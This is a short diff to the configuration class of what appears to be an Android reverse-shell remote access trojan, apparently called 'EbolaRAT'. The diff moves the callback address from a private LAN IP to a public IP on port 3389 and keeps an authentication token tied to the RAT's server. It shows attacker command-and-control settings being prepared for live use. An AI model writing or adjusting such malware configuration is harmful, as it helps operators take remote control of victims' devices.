@@ -1,8 +1,8 @@
 package com.example.reverseshell2;
 
 public class config {
-    public static String IP = "192.168.0.105";
-    public static String port = "8888";
+    public static String IP = "103.169.100.21";
+    public static String port = "3389";
     public static boolean icon = true;
     // [FIX] token optionnel (doit correspondre a EBOLARAT_TOKEN / --token cote serveur)
     public static String TOKEN = "";
